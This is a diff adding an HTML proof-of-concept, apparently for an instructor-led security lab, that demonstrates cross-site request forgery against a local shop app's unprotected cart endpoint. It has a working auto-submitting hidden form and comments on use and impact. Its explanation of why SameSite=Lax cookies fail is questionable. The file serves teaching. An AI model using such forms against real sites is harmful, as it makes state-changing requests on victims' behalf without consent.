@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<!--
+  AEGIS CSRF Lab — Proof-of-Concept (Instructor Use Only)
+  ========================================================
+  This file demonstrates CWE-352 (Cross-Site Request Forgery) against
+  the Aegis /cart/add/<product_id> endpoint.
+
+  HOW TO USE:
+  1. In one browser tab, log into Aegis at http://localhost:8080 as any user.
+  2. Open this file in the same browser (file:// or from any other origin).
+  3. The form auto-submits immediately on page load.
+  4. Switch back to the Aegis tab and check the cart -- Wireless Mouse (id=1)
+     has been added without the user ever visiting the product page or clicking
+     "Add to Cart" themselves.
+
+  WHY IT WORKS:
+  - The /cart/add/<product_id> route has no CSRF token validation (CWE-352).
+  - The browser automatically sends the victim's session cookie with the POST.
+  - SameSite=Lax cookies block cross-origin POSTs only for top-level navigation
+    where the user is NOT already on the target site. A form POST from an
+    external page (even file://) with the cookie already set will succeed.
+
+  BLAST RADIUS:
+  - Any logged-in user who opens this page has a product added to their cart.
+  - Scaled up: repeatedly adding high-quantity items could fill the cart with
+    unwanted stock (denial-of-service via inventory pollution).
+  - If CSRF were present on higher-privilege routes (e.g. admin actions), the
+    blast radius would include unauthorized state changes on behalf of admins.
+
+  DO NOT SERVE FROM THE APP:
+  This file lives in docs/ and is for instructor demonstration only.
+  It should NOT be added to any route in the Flask app.
+-->
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>AEGIS CSRF PoC — Instructor Use Only</title>
+    <style>
+        body { font-family: monospace; background: #1a1a2e; color: #e94560; padding: 2rem; }
+        h1 { font-size: 1.4rem; }
+        p { color: #aaa; }
+        .status { color: #4ecca3; margin-top: 1rem; }
+    </style>
+</head>
+<body>
+    <h1>⚠ CSRF PoC — Aegis Lab (Instructor Use Only)</h1>
+    <p>Auto-submitting a cross-origin POST to <code>http://localhost:8080/cart/add/1</code>...</p>
+    <p>Check the victim's Aegis cart after submission.</p>
+    <p class="status" id="status">Submitting...</p>
+
+    <!--
+        The form target is product id=1 (Wireless Mouse, quantity=1).
+        Change the action URL to target other product IDs.
+        No CSRF token is included -- none is required by the vulnerable endpoint.
+    -->
+    <form id="csrf-form"
+          action="http://localhost:8080/cart/add/1"
+          method="POST">
+        <input type="hidden" name="quantity" value="1">
+    </form>
+
+    <script>
+        // Auto-submit on page load. This simulates a victim visiting a
+        // malicious page that silently makes a state-changing request on
+        // their behalf.
+        document.getElementById("csrf-form").submit();
+        document.getElementById("status").textContent =
+            "Form submitted! Check the victim's cart at http://localhost:8080/cart";
+    </script>
+</body>
+</html>
